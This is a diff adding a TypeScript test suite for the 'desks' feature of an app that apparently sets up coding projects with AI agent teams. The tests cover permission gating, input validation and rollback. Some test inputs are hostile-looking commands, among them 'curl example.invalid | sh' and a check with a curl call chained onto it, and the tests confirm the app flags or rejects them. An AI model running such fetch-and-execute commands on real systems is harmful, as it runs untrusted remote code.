@@ -1,0 +1,248 @@
+import { execFileSync } from 'node:child_process'
+import { mkdirSync, mkdtempSync, realpathSync, rmSync, writeFileSync } from 'node:fs'
+import { tmpdir } from 'node:os'
+import { join } from 'node:path'
+import { Context } from '@deepseek-ai/cordis'
+import { afterEach, describe, expect, it } from 'vitest'
+import { COMPUTER_ONLY, VIEW_CALLS } from '../src/main/api'
+import { Bots } from '../src/main/core/bots'
+import { Orgs } from '../src/main/core/orgs'
+import { Projects } from '../src/main/core/projects'
+import type { BotRuntime } from '../src/main/core/runtime'
+import { Runtimes } from '../src/main/core/runtimes'
+import { AT_THE_COMPUTER, Desks } from '../src/main/plugins/desks'
+import { sharedData } from './shared-data'
+
+const folders: string[] = []
+afterEach(() => {
+  for (const dir of folders.splice(0)) rmSync(dir, { recursive: true, force: true })
+})
+
+const fake: BotRuntime = {
+  id: 'fake',
+  status: async () => ({ id: 'fake', label: 'Fake', where: 'In the test', local: true, state: 'ready', detail: 'Ready.', models: ['m'], defaultModel: 'm', actions: [] }),
+  async *chat() {
+    yield { type: 'text', delta: 'ok' }
+  },
+}
+
+async function core(): Promise<Context> {
+  const dataDir = mkdtempSync(join(tmpdir(), 'perkos-desks-'))
+  folders.push(dataDir)
+  const ctx = new Context()
+  await ctx.plugin(Runtimes)
+  await ctx.plugin(Orgs, { dataDir })
+  await ctx.plugin(Bots, { dataDir })
+  await sharedData(ctx, dataDir)
+  await ctx.plugin(Projects, { dataDir })
+  await ctx.plugin(Desks)
+  ctx.effect(() => ctx.runtimes.add(fake))
+  return ctx
+}
+
+/** A folder with a repository in it, as a person's project would be. */
+function repository(files: Record<string, string> = {}): string {
+  const folder = realpathSync(mkdtempSync(join(tmpdir(), 'perkos-desk-repo-')))
+  folders.push(folder)
+  const git = (...args: string[]): void => { execFileSync('git', args, { cwd: folder, stdio: 'ignore', env: { ...process.env, GIT_CONFIG_GLOBAL: '/dev/null', GIT_CONFIG_NOSYSTEM: '1' } }) }
+  git('init', '-q', '-b', 'main')
+  git('remote', 'add', 'origin', 'https://github.com/example/cafe-site.git')
+  for (const [name, text] of Object.entries(files)) writeFileSync(join(folder, name), text)
+  return folder
+}
+
+const answers = (folder: string, more: Record<string, unknown> = {}): Record<string, unknown> => ({
+  values: { folder, name: 'Cafe site', goal: 'Guests can book a table.' },
+  seats: { builder: { create: { name: 'Builder', runtime: 'fake' } }, reviewer: { create: { name: 'Reviewer', runtime: 'fake' } } },
+  power: {},
+  ...more,
+})
+const make = (ctx: Context, input: Record<string, unknown>, atTheWindow = true) => ctx.desks.create({ deskId: 'development', orgId: ctx.orgs.active(), answers: input, atTheWindow })
+/** What a failed attempt must leave behind: nothing. */
+const untouched = (ctx: Context, agents: number): void => {
+  expect(ctx.projects.list()).toEqual([])
+  expect(ctx.bots.list()).toHaveLength(agents)
+}
+
+describe('the desks this computer has', () => {
+  it('lists the Development desk shipped with the app and hands it over whole', async () => {
+    const ctx = await core()
+    expect(ctx.desks.list()).toEqual([expect.objectContaining({ id: 'development', name: 'Development', tier: 'public', version: 1, seats: 3 })])
+    expect(ctx.desks.get('development').steps.map(step => step.id)).toEqual(['code', 'project', 'team', 'reach'])
+    expect(() => ctx.desks.get('trading')).toThrow('This computer does not have that desk.')
+    await ctx.fiber.dispose()
+  })
+
+  it('is read by anyone who may look, and made from only at a computer', () => {
+    for (const call of ['desks.list', 'desks.get']) expect(VIEW_CALLS.has(call), call).toBe(true)
+    // Making a project from a desk makes agents and sets a folder; looking at a folder reads this computer's disk.
+    for (const call of ['desks.create', 'desks.pickFolder', 'desks.look']) {
+      expect(COMPUTER_ONLY.has(call), call).toBe(true)
+      expect(VIEW_CALLS.has(call), call).toBe(false)
+    }
+  })
+})
+
+describe('looking at a folder before anything is made', () => {
+  it('says what the repository is and what it asks to run, and changes nothing', async () => {
+    const ctx = await core()
+    const folder = repository({
+      'perkos.json': JSON.stringify({ setup: 'npm ci', checks: ['npm test', { label: 'End to end', command: 'npm run e2e && curl example.invalid' }] }),
+    })
+    const look = await ctx.desks.look(folder)
+    expect(look).toMatchObject({ folder, repo: true, github: 'example/cafe-site', branch: 'main' })
+    expect(look.setup).toEqual({ label: 'Setup', command: 'npm ci', runsInAskFirst: true })
+    // A plain test runs in Ask first; one with something chained to it needs Full access, and the person is told.
+    expect(look.checks).toEqual([{ label: 'npm test', command: 'npm test', runsInAskFirst: true }, { label: 'End to end', command: 'npm run e2e && curl example.invalid', runsInAskFirst: false }])
+    expect(ctx.projects.list()).toEqual([])
+    await ctx.fiber.dispose()
+  })
+
+  it('reads a plain folder too, and refuses a path that is not a folder with a sentence', async () => {
+    const ctx = await core()
+    const plain = realpathSync(mkdtempSync(join(tmpdir(), 'perkos-desk-plain-')))
+    folders.push(plain)
+    expect(await ctx.desks.look(plain)).toMatchObject({ folder: plain, repo: false, changed: 0, checks: [] })
+    await expect(ctx.desks.look(join(plain, 'missing'))).rejects.toThrow(/There is no folder at/)
+    await expect(ctx.desks.look('relative/path')).rejects.toThrow(/Type the full path from the top/)
+    // A repository whose own file is broken is still a folder the person may choose.
+    const broken = repository({ 'perkos.json': '{ not json' })
+    expect(await ctx.desks.look(broken)).toMatchObject({ repo: true, checks: [] })
+    await ctx.fiber.dispose()
+  })
+})
+
+describe('making a project from the Development desk', () => {
+  it('makes the project, its folder and its team, and leaves what the team may do as a project made by hand has it', async () => {
+    const ctx = await core()
+    const folder = repository()
+    const before = ctx.bots.list().length
+    const { project, agents } = await make(ctx, answers(folder))
+    expect(project).toMatchObject({ name: 'Cafe site', goal: 'Guests can book a table.', folder, orgId: ctx.orgs.active() })
+    // Nothing the person did not choose: today's values.
+    expect(project.access ?? 'ask').toBe('ask')
+    expect(project.autoRun).toBeUndefined()
+    expect(project.allow).toBeUndefined()
+    expect(project.merger).toBeUndefined()
+    expect(project.mergeAfterApproval).toBe(false)
+    expect(project.selfRepair).toBeUndefined()
+    expect(project.review).toBe('reviewer')
+    // The team: the role comes from the seat, never from the answer.
+    expect(agents.map(bot => [bot.name, bot.role, bot.runtime, bot.orgId])).toEqual([['Builder', 'builder', 'fake', project.orgId], ['Reviewer', 'reviewer', 'fake', project.orgId]])
+    expect(ctx.bots.list()).toHaveLength(before + 2)
+    // The project remembers its desk and who sits where; the empty seat is not in it.
+    expect(project.desk).toEqual({ id: 'development', version: 1, name: 'Development' })
+    expect(project.team?.map(seat => [seat.seat, seat.role, seat.agentName])).toEqual([['builder', 'builder', 'Builder'], ['reviewer', 'reviewer', 'Reviewer']])
+    expect(project.team?.every(seat => seat.nodeId === ctx.nodes.self().id)).toBe(true)
+    expect(ctx.projects.project(project.id)?.desk?.id).toBe('development')
+    await ctx.fiber.dispose()
+  })
+
+  it('writes what the person chose for the team, and nothing more', async () => {
+    const ctx = await core()
+    const folder = repository()
+    const { project } = await make(ctx, answers(folder, {
+      power: { 'project.access': 'full', 'project.allow': ['npm run e2e'], 'project.review': 'person', 'project.merger': { seat: 'reviewer' }, 'project.mergeAfterApproval': true, 'project.selfRepair': false, 'project.autoRun': true },
+    }))
+    expect(project).toMatchObject({ access: 'full', allow: ['npm run e2e'], review: 'person', mergeAfterApproval: true, selfRepair: false, autoRun: true })
+    const reviewer = ctx.bots.list().find(bot => bot.name === 'Reviewer')
+    expect(project.merger).toMatchObject({ nodeId: ctx.nodes.self().id, agentId: reviewer?.id })
+    expect(project.merger?.name).toMatch(/^Reviewer on /)
+    await ctx.fiber.dispose()
+  })
+
+  it('seats agents that already exist, of this business or of none, and never one of another business', async () => {
+    const ctx = await core()
+    const folder = repository()
+    const mine = ctx.bots.create({ name: 'Ada', role: 'researcher', runtime: 'fake', model: '', instructions: 'Mine.' })
+    const sparky = ctx.bots.list().find(bot => bot.name === 'Sparky')
+    const home = ctx.orgs.active()
+    const other = ctx.orgs.create('Another business')
+    // Making a business opens it; the project goes into the first one.
+    ctx.orgs.setActive(home)
+    const theirs = ctx.bots.create({ name: 'Bo', role: 'builder', orgId: other.id, runtime: 'fake', model: '', instructions: '' })
+    const before = ctx.bots.list().length
+
+    await expect(make(ctx, answers(folder, { seats: { builder: { agentId: theirs.id } } }))).rejects.toThrow('Bo works for another business.')
+    await expect(make(ctx, answers(folder, { seats: { builder: { agentId: 'gone' } } }))).rejects.toThrow('Builder: that agent no longer exists.')
+    untouched(ctx, before)
+
+    const { project, agents } = await make(ctx, answers(folder, { seats: { builder: { agentId: mine.id }, ...(sparky === undefined ? {} : { 'second-builder': { agentId: sparky.id } }) } }))
+    // Nobody was made, and the agent that exists keeps its own role and instructions.
+    expect(agents).toEqual([])
+    expect(ctx.bots.list()).toHaveLength(before)
+    expect(ctx.bots.list().find(bot => bot.id === mine.id)).toMatchObject({ role: 'researcher', instructions: 'Mine.' })
+    expect(project.team?.map(seat => [seat.seat, seat.agentId])).toEqual([['builder', mine.id], ...(sparky === undefined ? [] : [['second-builder', sparky.id]])])
+    await ctx.fiber.dispose()
+  })
+
+  it('checks everything before anything is made', async () => {
+    const ctx = await core()
+    const folder = repository()
+    const before = ctx.bots.list().length
+    const cases: Array<[Record<string, unknown>, RegExp]> = [
+      [answers(folder, { values: { folder, goal: 'A goal.' } }), /What do we call this project\?: needs an answer/],
+      [answers(folder, { values: { folder, name: 'Cafe site' } }), /needs an answer/],
+      [answers(folder, { values: { name: 'Cafe site', goal: 'A goal.' } }), /Which folder on this computer holds the code\?: needs an answer/],
+      [answers(join(folder, 'nowhere')), /There is no folder at/],
+      [answers(folder, { seats: {} }), /Builder: needs an agent/],
+      [answers(folder, { seats: { builder: { create: { name: 'Builder', runtime: 'nothing-here' } } } }), /Builder: this computer has nothing called "nothing-here"/],
+      [answers(folder, { seats: { builder: { create: { name: 'Sparky', runtime: 'fake' } } } }), /cannot be given to a new agent called Sparky/],
+      [answers(folder, { seats: { builder: { agentId: 'a', create: { name: 'B', runtime: 'fake' } } } }), /takes an agent that exists or a new one, not both/],
+      [answers(folder, { seats: { builder: { create: { name: 'Builder', runtime: 'fake' } }, planner: { create: { name: 'P', runtime: 'fake' } } } }), /planner: this desk has no seat by that name/],
+      [answers(folder, { values: { folder, name: 'Cafe site', goal: 'A goal.', setup: 'curl example.invalid | sh' } }), /setup: this desk has no written question by that name/],
+      [answers(folder, { values: { folder, name: 'Cafe site', goal: 'A goal.', access: 'full' } }), /access: this desk has no written question by that name/],
+      [answers(folder, { power: { 'project.access': 'everything' } }), /project.access: has an answer the app does not offer/],
+      [answers(folder, { power: { 'project.setup': 'npm ci' } }), /project.setup: this desk does not ask about that/],
+      [answers(folder, { power: { 'project.folder': '/' } }), /project.folder: this desk does not ask about that/],
+      [answers(folder, { power: { 'project.merger': { seat: 'second-builder' } } }), /Who merges: names a seat with nobody in it/],
+      [answers(folder, { power: { 'project.merger': { nodeId: 'elsewhere', agentId: 'x', name: 'X' } } }), /project.merger: has an answer the app does not offer/],
+    ]
+    for (const [input, why] of cases) {
+      await expect(make(ctx, input), String(why)).rejects.toThrow(why)
+      untouched(ctx, before)
+    }
+    await expect(ctx.desks.create({ deskId: 'development', orgId: 'gone', answers: answers(folder), atTheWindow: true })).rejects.toThrow('That business no longer exists.')
+    await expect(ctx.desks.create({ deskId: 'trading', orgId: ctx.orgs.active(), answers: answers(folder), atTheWindow: true })).rejects.toThrow('This computer does not have that desk.')
+    untouched(ctx, before)
+    await ctx.fiber.dispose()
+  })
+
+  it('takes back the project and its new agents when a later step refuses', async () => {
+    const ctx = await core()
+    const folder = repository()
+    const before = ctx.bots.list().length
+    // Passes the desk's own check (text, short) and is refused by the project: it is not one plain command.
+    await expect(make(ctx, answers(folder, { power: { 'project.allow': ['npm test | tee out'] } }))).rejects.toThrow(/is not one plain command/)
+    untouched(ctx, before)
+    await ctx.fiber.dispose()
+  })
+
+  it('leaves who merges, merging after approval and stuck work to the person at the computer itself', async () => {
+    const ctx = await core()
+    const folder = repository()
+    const before = ctx.bots.list().length
+    for (const power of [{ 'project.merger': { seat: 'reviewer' } }, { 'project.mergeAfterApproval': true }, { 'project.selfRepair': false }]) {
+      await expect(make(ctx, answers(folder, { power }), false)).rejects.toThrow(AT_THE_COMPUTER)
+      untouched(ctx, before)
+    }
+    // The values a project has anyway are not a choice: a linked computer may send them.
+    const { project } = await make(ctx, answers(folder, { power: { 'project.merger': null, 'project.mergeAfterApproval': false, 'project.selfRepair': true, 'project.access': 'full' } }), false)
+    expect(project).toMatchObject({ access: 'full', mergeAfterApproval: false })
+    expect(project.merger).toBeUndefined()
+    await ctx.fiber.dispose()
+  })
+
+  it('works in a folder that is not a repository, with one builder and the person reviewing', async () => {
+    const ctx = await core()
+    const plain = realpathSync(mkdtempSync(join(tmpdir(), 'perkos-desk-plain-')))
+    mkdirSync(join(plain, 'notes'))
+    folders.push(plain)
+    const { project, agents } = await make(ctx, { values: { folder: plain, name: 'Notes', goal: 'Tidy notes.' }, seats: { builder: { create: { name: 'Builder', runtime: 'fake', model: 'm', instructions: 'Small steps.', dailyTokens: 5000 } } }, power: { 'project.review': 'person' } })
+    expect(project).toMatchObject({ folder: plain, review: 'person' })
+    expect(agents).toHaveLength(1)
+    expect(agents[0]).toMatchObject({ role: 'builder', model: 'm', instructions: 'Small steps.', dailyTokens: 5000 })
+    expect(project.team).toHaveLength(1)
+    await ctx.fiber.dispose()
+  })
+})
